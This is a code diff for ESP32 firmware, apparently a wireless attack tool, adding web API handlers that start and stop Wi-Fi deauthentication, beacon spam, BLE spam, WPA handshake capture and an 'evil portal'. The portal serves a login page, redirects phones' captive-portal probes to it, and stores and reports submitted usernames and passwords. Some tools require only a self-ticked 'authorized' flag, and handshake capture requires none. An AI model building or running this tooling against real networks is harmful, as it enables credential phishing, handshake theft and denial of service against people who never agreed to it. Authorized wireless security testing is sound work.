@@ -17,10 +17,17 @@
 #include "freertos/task.h"
 #include "sdkconfig.h"
 
+#include "chimera_mac.h"
+#include "chimera_radio.h"
 #include "chimera_settings.h"
 #include "chimera_tool.h"
 #include "chimera_version.h"
+#include "mod_beacon.h"
 #include "mod_ble_scan.h"
+#include "mod_ble_spam.h"
+#include "mod_deauth.h"
+#include "mod_evilportal.h"
+#include "mod_monitor.h"
 #include "mod_scan.h"
 #include "radio_core.h"
 #include "sysmon.h"
@@ -265,12 +272,12 @@ static esp_err_t sysinfo_get(httpd_req_t *req)
     int n = snprintf(buf, sizeof(buf),
                      "{\"cpu\":%u,\"mem_used\":%u,\"mem_total\":%lu,\"mem_free\":%lu,"
                      "\"heap_free\":%lu,\"heap_min\":%lu,\"largest\":%lu,"
-                     "\"uptime\":%lu,\"tasks\":%u}",
+                     "\"uptime\":%lu,\"tasks\":%u,\"cpu_mhz\":%d}",
                      (unsigned)m.cpu_pct, (unsigned)m.mem_used_pct,
                      (unsigned long)m.mem_total, (unsigned long)m.mem_free,
                      (unsigned long)m.heap_free, (unsigned long)m.heap_min,
                      (unsigned long)m.largest_block, (unsigned long)m.uptime_s,
-                     (unsigned)m.task_count);
+                     (unsigned)m.task_count, CONFIG_ESP_DEFAULT_CPU_FREQ_MHZ);
     if (n <= 0 || n >= (int)sizeof(buf)) {
         return httpd_resp_send_500(req);
     }
@@ -623,6 +630,340 @@ static esp_err_t reboot_post(httpd_req_t *req)
     return ESP_OK;
 }
 
+
+/* ---------------- 攻击 / 测试工具 API（仅授权网络） ---------------- */
+
+static esp_err_t reply_bad(httpd_req_t *req, const char *what)
+{
+    char resp[160];
+    snprintf(resp, sizeof(resp), "{\"ok\":false,\"err\":\"bad or missing: %s\"}", what);
+    httpd_resp_set_status(req, "400 Bad Request");
+    return httpd_resp_sendstr(req, resp);
+}
+
+static esp_err_t reply_forbidden(httpd_req_t *req)
+{
+    httpd_resp_set_status(req, "403 Forbidden");
+    return httpd_resp_sendstr(req,
+        "{\"ok\":false,\"err\":\"authorization required: 仅限自有或已获书面授权的网络，请先勾选授权确认\"}");
+}
+
+static esp_err_t reply_err(httpd_req_t *req, esp_err_t err)
+{
+    httpd_resp_set_type(req, "application/json");
+    if (err == ESP_OK) {
+        return httpd_resp_sendstr(req, "{\"ok\":true}");
+    }
+    if (err == ESP_ERR_INVALID_STATE) {
+        httpd_resp_set_status(req, "409 Conflict");
+        return httpd_resp_sendstr(req, "{\"ok\":false,\"err\":\"busy: radio in use or already running\"}");
+    }
+    char resp[128];
+    snprintf(resp, sizeof(resp), "{\"ok\":false,\"err\":\"%s\"}", esp_err_to_name(err));
+    httpd_resp_set_status(req, "400 Bad Request");
+    return httpd_resp_sendstr(req, resp);
+}
+
+static esp_err_t attack_start_post(httpd_req_t *req)
+{
+    char body[384];
+    int r = read_body(req, body, sizeof(body));
+    httpd_resp_set_type(req, "application/json");
+    if (r == -1) {
+        httpd_resp_set_status(req, "413 Payload Too Large");
+        return httpd_resp_sendstr(req, "{\"ok\":false,\"err\":\"body too large\"}");
+    }
+    if (r < 0) {
+        httpd_resp_set_status(req, "400 Bad Request");
+        return httpd_resp_sendstr(req, "{\"ok\":false,\"err\":\"recv failed\"}");
+    }
+
+    char tool[16];
+    if (!form_get(body, "tool", tool, sizeof(tool))) {
+        return reply_bad(req, "tool");
+    }
+    char authv[8] = "";
+    bool authorized = form_get(body, "authorized", authv, sizeof(authv)) && strcmp(authv, "1") == 0;
+
+    char val[64];
+    char val2[64];
+
+    if (strcmp(tool, "deauth") == 0) {
+        if (!authorized) {
+            return reply_forbidden(req);
+        }
+        uint8_t bssid[6], client[6];
+        if (!form_get(body, "bssid", val, sizeof(val)) || !chimera_mac_parse(val, bssid)) {
+            return reply_bad(req, "bssid");
+        }
+        long ch = 1, band = 0, secs = 30;
+        if (form_get(body, "ch", val, sizeof(val))) ch = strtol(val, NULL, 10);
+        if (form_get(body, "band", val, sizeof(val))) band = strtol(val, NULL, 10);
+        if (form_get(body, "secs", val, sizeof(val))) secs = strtol(val, NULL, 10);
+        if (!radio_core_channel_valid((radio_band_t)(band ? 1 : 0), (uint8_t)ch) || ch < 1) {
+            return reply_bad(req, "ch/band");
+        }
+        if (secs < 0 || secs > 3600) {
+            return reply_bad(req, "secs");
+        }
+        bool has_client = false;
+        if (form_get(body, "client", val, sizeof(val)) && val[0] != '\0') {
+            if (!chimera_mac_parse(val, client)) {
+                return reply_bad(req, "client");
+            }
+            has_client = true;
+        }
+        mod_deauth_configure(bssid, (uint8_t)ch, band ? 1 : 0, has_client ? client : NULL, (uint16_t)secs);
+        const chimera_tool_t *t = chimera_tool_find("wifi.deauth");
+        return reply_err(req, t != NULL ? t->run(0, NULL) : ESP_ERR_NOT_FOUND);
+    }
+
+    if (strcmp(tool, "beacon") == 0) {
+        if (!authorized) {
+            return reply_forbidden(req);
+        }
+        long ch = 6, mode = 0, interval = 50, secs = 30;
+        if (form_get(body, "ch", val, sizeof(val))) ch = strtol(val, NULL, 10);
+        if (form_get(body, "mode", val, sizeof(val))) mode = strtol(val, NULL, 10);
+        if (form_get(body, "interval", val, sizeof(val))) interval = strtol(val, NULL, 10);
+        if (form_get(body, "secs", val, sizeof(val))) secs = strtol(val, NULL, 10);
+        if (ch < 1 || ch > 13 || (mode != 0 && mode != 1) ||
+            interval < 10 || interval > 1000 || secs < 0 || secs > 3600) {
+            return reply_bad(req, "beacon params");
+        }
+        mod_beacon_configure((uint8_t)ch, (uint8_t)mode, (uint16_t)interval, (uint16_t)secs);
+        const chimera_tool_t *t = chimera_tool_find("wifi.beacon");
+        return reply_err(req, t != NULL ? t->run(0, NULL) : ESP_ERR_NOT_FOUND);
+    }
+
+    if (strcmp(tool, "portal") == 0) {
+        if (!authorized) {
+            return reply_forbidden(req);
+        }
+        return reply_err(req, mod_evilportal_start());
+    }
+
+    if (strcmp(tool, "eapol") == 0) {
+        uint8_t bssid[6];
+        if (!form_get(body, "bssid", val, sizeof(val)) || !chimera_mac_parse(val, bssid)) {
+            return reply_bad(req, "bssid");
+        }
+        long ch = 6, band = 0, secs = 30;
+        if (form_get(body, "ch", val, sizeof(val))) ch = strtol(val, NULL, 10);
+        if (form_get(body, "band", val2, sizeof(val2))) band = strtol(val2, NULL, 10);
+        if (form_get(body, "secs", val2, sizeof(val2))) secs = strtol(val2, NULL, 10);
+        if (!radio_core_channel_valid((radio_band_t)(band ? 1 : 0), (uint8_t)ch) || ch < 1) {
+            return reply_bad(req, "ch/band");
+        }
+        if (secs < 1 || secs > 3600) {
+            return reply_bad(req, "secs");
+        }
+        mod_eapol_configure(bssid, (uint8_t)ch, band ? 1 : 0, (uint16_t)secs);
+        const chimera_tool_t *t = chimera_tool_find("wifi.eapol");
+        return reply_err(req, t != NULL ? t->run(0, NULL) : ESP_ERR_NOT_FOUND);
+    }
+
+    if (strcmp(tool, "detect") == 0 || strcmp(tool, "monitor") == 0) {
+        long ch = 0;
+        if (form_get(body, "ch", val, sizeof(val))) ch = strtol(val, NULL, 10);
+        if (ch < 0 || ch > 13) {
+            return reply_bad(req, "ch");
+        }
+        mod_monitor_configure_channel((uint8_t)ch);
+        const chimera_tool_t *t = chimera_tool_find(strcmp(tool, "detect") == 0 ? "detect.deauth" : "wifi.monitor");
+        return reply_err(req, t != NULL ? t->run(0, NULL) : ESP_ERR_NOT_FOUND);
+    }
+
+    if (strcmp(tool, "blespam") == 0) {
+        if (!authorized) {
+            return reply_forbidden(req);
+        }
+        long mode = 0, secs = 30;
+        if (form_get(body, "mode", val, sizeof(val))) mode = strtol(val, NULL, 10);
+        if (form_get(body, "secs", val2, sizeof(val2))) secs = strtol(val2, NULL, 10);
+        if (mode < 0 || mode > 4 || secs < 0 || secs > 3600) {
+            return reply_bad(req, "blespam params");
+        }
+        mod_ble_spam_configure((uint8_t)mode, (uint16_t)secs);
+        const chimera_tool_t *t = chimera_tool_find("ble.spam");
+        return reply_err(req, t != NULL ? t->run(0, NULL) : ESP_ERR_NOT_FOUND);
+    }
+
+    return reply_bad(req, "tool");
+}
+
+static esp_err_t attack_stop_post(httpd_req_t *req)
+{
+    char body[128];
+    int r = read_body(req, body, sizeof(body));
+    httpd_resp_set_type(req, "application/json");
+    if (r < 0) {
+        httpd_resp_set_status(req, "400 Bad Request");
+        return httpd_resp_sendstr(req, "{\"ok\":false,\"err\":\"recv failed\"}");
+    }
+    char tool[16];
+    if (!form_get(body, "tool", tool, sizeof(tool))) {
+        return reply_bad(req, "tool");
+    }
+    esp_err_t err = ESP_ERR_INVALID_ARG;
+    if (strcmp(tool, "deauth") == 0) {
+        err = mod_deauth_stop();
+    } else if (strcmp(tool, "beacon") == 0) {
+        err = mod_beacon_stop();
+    } else if (strcmp(tool, "portal") == 0) {
+        err = mod_evilportal_stop();
+    } else if (strcmp(tool, "eapol") == 0 || strcmp(tool, "detect") == 0 || strcmp(tool, "monitor") == 0) {
+        err = mod_monitor_stop();
+    } else if (strcmp(tool, "blespam") == 0) {
+        err = mod_ble_spam_stop();
+    } else if (strcmp(tool, "scan") == 0) {
+        const chimera_tool_t *t = chimera_tool_find("wifi.scan");
+        err = (t != NULL && t->stop != NULL) ? t->stop() : ESP_ERR_NOT_FOUND;
+    } else if (strcmp(tool, "blescan") == 0) {
+        const chimera_tool_t *t = chimera_tool_find("ble.scan");
+        err = (t != NULL && t->stop != NULL) ? t->stop() : ESP_ERR_NOT_FOUND;
+    } else {
+        return reply_bad(req, "tool");
+    }
+    return reply_err(req, err);
+}
+
+static esp_err_t attack_status_get(httpd_req_t *req)
+{
+    cw_t w;
+    cw_begin(&w, req, "application/json");
+
+    const char *owner = chimera_radio_owner();
+    cw_printf(&w, "{\"radio\":\"%s\",", owner != NULL ? owner : "");
+
+    mod_deauth_status_t d;
+    mod_deauth_get_status(&d);
+    cw_printf(&w, "\"deauth\":{\"running\":%s,\"done\":%s,\"sent\":%lu,\"failed\":%lu,\"last_err\":%d},",
+              d.running ? "true" : "false", d.done ? "true" : "false",
+              (unsigned long)d.sent, (unsigned long)d.failed, (int)d.last_err);
+
+    mod_beacon_status_t b;
+    mod_beacon_get_status(&b);
+    cw_printf(&w, "\"beacon\":{\"running\":%s,\"done\":%s,\"sent\":%lu,\"failed\":%lu},",
+              b.running ? "true" : "false", b.done ? "true" : "false",
+              (unsigned long)b.sent, (unsigned long)b.failed);
+
+    mod_evilportal_status_t p;
+    mod_evilportal_get_status(&p);
+    cw_printf(&w, "\"portal\":{\"running\":%s,\"dns\":%lu,\"http\":%lu,\"creds\":[",
+              p.running ? "true" : "false", (unsigned long)p.dns_queries, (unsigned long)p.http_hits);
+    int cn = mod_evilportal_cred_count();
+    for (int i = 0; i < cn; i++) {
+        mod_evilportal_cred_t c;
+        if (!mod_evilportal_get_cred(i, &c)) {
+            continue;
+        }
+        char u[33 * 6 + 1];
+        char pw[33 * 6 + 1];
+        json_escape(c.user, u, sizeof(u));
+        json_escape(c.pass, pw, sizeof(pw));
+        cw_printf(&w, "%s{\"user\":\"%s\",\"pass\":\"%s\"}", i > 0 ? "," : "", u, pw);
+    }
+    cw_printf(&w, "]},");
+
+    mod_eapol_info_t e;
+    mod_eapol_get_status(&e);
+    mod_monitor_stats_t ms;
+    mod_monitor_get_stats(&ms);
+    cw_printf(&w, "\"eapol\":{\"running\":%s,\"done\":%s,\"m1\":%s,\"m2\":%s,\"m3\":%s,\"m4\":%s,"
+                  "\"complete\":%s,\"frames\":%lu},",
+              e.running ? "true" : "false", e.done ? "true" : "false",
+              e.m1 ? "true" : "false", e.m2 ? "true" : "false",
+              e.m3 ? "true" : "false", e.m4 ? "true" : "false",
+              e.complete ? "true" : "false", (unsigned long)e.frames);
+
+    cw_printf(&w, "\"detect\":{\"running\":%s,\"list\":[",
+              (ms.running && ms.mode == MOD_MON_DETECT) ? "true" : "false");
+    mod_detect_entry_t ents[MOD_DETECT_MAX];
+    int dn = mod_detect_get_entries(ents, MOD_DETECT_MAX);
+    for (int i = 0; i < dn; i++) {
+        char bssid[18];
+        chimera_mac_fmt(ents[i].bssid, bssid);
+        cw_printf(&w, "%s{\"bssid\":\"%s\",\"ch\":%u,\"rssi\":%d,\"count\":%lu,\"type\":\"%s\",\"reason\":%u}",
+                  i > 0 ? "," : "", bssid, (unsigned)ents[i].channel, (int)ents[i].rssi,
+                  (unsigned long)ents[i].count,
+                  ents[i].last_type == 0 ? "deauth" : "disassoc",
+                  (unsigned)ents[i].last_reason);
+    }
+    cw_printf(&w, "]},");
+
+    cw_printf(&w, "\"monitor\":{\"running\":%s,\"mode\":%u,\"ch\":%u,\"total\":%lu,\"mgmt\":%lu,"
+                  "\"ctrl\":%lu,\"data\":%lu,\"beacon\":%lu,\"probe\":%lu,\"deauth\":%lu,"
+                  "\"disassoc\":%lu,\"eapol\":%lu},",
+              (ms.running && ms.mode == MOD_MON_MONITOR) ? "true" : "false",
+              (unsigned)ms.mode, (unsigned)ms.channel,
+              (unsigned long)ms.total, (unsigned long)ms.mgmt, (unsigned long)ms.ctrl,
+              (unsigned long)ms.data, (unsigned long)ms.beacon, (unsigned long)ms.probe_req,
+              (unsigned long)ms.deauth, (unsigned long)ms.disassoc, (unsigned long)ms.eapol_frames);
+
+    mod_ble_spam_status_t bs;
+    mod_ble_spam_get_status(&bs);
+    cw_printf(&w, "\"blespam\":{\"running\":%s,\"done\":%s,\"sent\":%lu,\"errors\":%lu}",
+              bs.running ? "true" : "false", bs.done ? "true" : "false",
+              (unsigned long)bs.sent, (unsigned long)bs.errors);
+
+    cw_end_json(&w);
+    return ESP_OK;
+}
+
+/* ---------------- Evil Portal 页面与 Captive Portal 探测 ---------------- */
+
+static esp_err_t portal_get(httpd_req_t *req)
+{
+    if (!mod_evilportal_is_running()) {
+        httpd_resp_set_status(req, "404 Not Found");
+        httpd_resp_set_type(req, "text/plain");
+        return httpd_resp_sendstr(req, "portal not active");
+    }
+    mod_evilportal_note_http();
+    httpd_resp_set_type(req, "text/html; charset=utf-8");
+    httpd_resp_set_hdr(req, "Cache-Control", "no-store");
+    return httpd_resp_sendstr(req, mod_evilportal_page_html());
+}
+
+static esp_err_t portal_login_post(httpd_req_t *req)
+{
+    char body[256];
+    int r = read_body(req, body, sizeof(body));
+    httpd_resp_set_type(req, "text/html; charset=utf-8");
+    if (r < 0) {
+        httpd_resp_set_status(req, "400 Bad Request");
+        return httpd_resp_sendstr(req, "bad request");
+    }
+    if (!mod_evilportal_is_running()) {
+        httpd_resp_set_status(req, "404 Not Found");
+        return httpd_resp_sendstr(req, "portal not active");
+    }
+    char user[64] = "";
+    char pass[64] = "";
+    (void)form_get(body, "user", user, sizeof(user));
+    (void)form_get(body, "pass", pass, sizeof(pass));
+    mod_evilportal_note_http();
+    (void)mod_evilportal_submit(user, pass);
+    httpd_resp_set_hdr(req, "Cache-Control", "no-store");
+    return httpd_resp_sendstr(req, mod_evilportal_ok_html());
+}
+
+/* iOS / Android / Windows / Firefox 的 Captive Portal 探测路径：302 跳到门户页 */
+static esp_err_t captive_get(httpd_req_t *req)
+{
+    if (!mod_evilportal_is_running()) {
+        httpd_resp_set_status(req, "404 Not Found");
+        httpd_resp_set_type(req, "text/plain");
+        return httpd_resp_sendstr(req, "not found");
+    }
+    mod_evilportal_note_http();
+    httpd_resp_set_status(req, "302 Found");
+    httpd_resp_set_hdr(req, "Location", "http://192.168.4.1/portal");
+    httpd_resp_set_hdr(req, "Cache-Control", "no-store");
+    return httpd_resp_send(req, NULL, 0);
+}
+
 /* ---------------- 启动 ---------------- */
 
 esp_err_t webui_start(void)
@@ -662,7 +1003,7 @@ esp_err_t webui_start(void)
     }
 
     httpd_config_t config = HTTPD_DEFAULT_CONFIG();
-    config.max_uri_handlers = 20;
+    config.max_uri_handlers = 36;
     config.stack_size = 10240;
     config.lru_purge_enable = true;
 
@@ -690,6 +1031,19 @@ esp_err_t webui_start(void)
         { .uri = "/api/settings/reset", .method = HTTP_POST, .handler = settings_reset_post },
         { .uri = "/api/info",           .method = HTTP_GET,  .handler = info_get },
         { .uri = "/api/reboot",         .method = HTTP_POST, .handler = reboot_post },
+        { .uri = "/api/attack/status",  .method = HTTP_GET,  .handler = attack_status_get },
+        { .uri = "/api/attack/start",   .method = HTTP_POST, .handler = attack_start_post },
+        { .uri = "/api/attack/stop",    .method = HTTP_POST, .handler = attack_stop_post },
+        { .uri = "/portal",             .method = HTTP_GET,  .handler = portal_get },
+        { .uri = "/portal/login",       .method = HTTP_POST, .handler = portal_login_post },
+        { .uri = "/generate_204",       .method = HTTP_GET,  .handler = captive_get },
+        { .uri = "/gen_204",            .method = HTTP_GET,  .handler = captive_get },
+        { .uri = "/hotspot-detect.html",.method = HTTP_GET,  .handler = captive_get },
+        { .uri = "/library/test/success.html", .method = HTTP_GET, .handler = captive_get },
+        { .uri = "/connecttest.txt",    .method = HTTP_GET,  .handler = captive_get },
+        { .uri = "/ncsi.txt",           .method = HTTP_GET,  .handler = captive_get },
+        { .uri = "/canonical.html",     .method = HTTP_GET,  .handler = captive_get },
+        { .uri = "/success.txt",        .method = HTTP_GET,  .handler = captive_get },
     };
     for (size_t i = 0; i < sizeof(uris) / sizeof(uris[0]); i++) {
         httpd_register_uri_handler(s_server, &uris[i]);
